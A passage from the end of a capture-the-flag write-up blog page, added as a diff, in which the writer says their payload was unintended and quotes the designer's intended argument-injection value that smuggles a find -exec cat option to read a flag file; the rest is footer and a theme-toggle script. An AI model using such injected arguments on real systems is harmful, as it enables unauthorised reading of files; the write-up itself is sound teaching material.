+<p>While chatting with the author about my solution, It turns out my payload wasn't an inteded solution when he was desining the challenge, he had in mind something like: <code>head  1",/tmp/ping_log -exec cat /home/clid/flag.txt "</code> which is also argument injection except he does it on <code>find</code> itself and not <code>head</code> as we did. Anyway you can check his official writeup in the second paragraph of this page for more details on his solution.</p>
+</div>
+<p>I really enjoyed the three of these challenges, and I could tell how much effort was put into creating them, so props to the author for such unique scenarios!</p>
+
+  </main>
+  <p>
+        Tags:
+          <a href="https://hegz.io/tags/hardware/">#hardware</a>
+  </p><footer>
+</footer>
+<button id="theme-toggle" type="button" aria-label="Toggle light/dark theme">◐</button>
+<script>
+  document.getElementById("theme-toggle").onclick = function () {
+    var d = document.documentElement;
+    var dark = d.dataset.theme ? d.dataset.theme === "dark" : matchMedia("(prefers-color-scheme: dark)").matches;
+    d.dataset.theme = dark ? "light" : "dark";
+    localStorage.setItem("theme", d.dataset.theme);
+  };
+</script>
+</body>
+</html>
